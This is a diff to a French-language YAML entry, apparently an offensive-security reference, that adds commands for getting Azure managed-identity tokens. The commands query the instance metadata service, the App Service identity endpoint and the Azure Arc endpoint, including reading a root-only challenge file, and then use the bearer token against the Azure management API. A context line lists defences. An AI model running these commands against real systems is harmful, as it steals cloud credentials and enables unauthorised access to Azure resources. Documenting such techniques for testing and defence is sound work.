@@ -38,5 +38,7 @@ sections:
       - "**Parade** : rôles de l'identité au strict minimum, filtrer l'IMDS (pas d'accès réseau à 169.254.169.254 pour les process non approuvés), logs d'accès Key Vault."
   - titre: Outils
     points:
-      - "`curl -H 'Metadata: true' 'http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://vault.azure.net'`."
-      - "`ROADtools`, `AzureCli` pour consommer les jetons obtenus."
+
+      - "VM Azure : `curl -s -H Metadata:true 'http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https%3A%2F%2Fmanagement.azure.com%2F'` — `client_id=<id>` pour une identité affectée à l'utilisateur ; un SSRF suffit si l'en-tête `Metadata` passe."
+      - "App Service / Functions : `Invoke-RestMethod -Headers @{'X-IDENTITY-HEADER'=$env:IDENTITY_HEADER} -Uri \"$env:IDENTITY_ENDPOINT?resource=https://vault.azure.net&api-version=2019-08-01\"` ; Azure Arc : relever le défi `WWW-Authenticate Basic realm=<fichier>` (lecture en root) puis `curl -H Metadata:true -H \"Authorization: Basic $(cat <fichier>)\" 'http://127.0.0.1:40342/metadata/identity/oauth2/token?api-version=2019-11-01&resource=…'`."
+      - "Utiliser le jeton : `curl -H 'Authorization: Bearer <jeton>' 'https://management.azure.com/subscriptions?api-version=2020-01-01'` ou contre Graph selon la `resource` demandée."
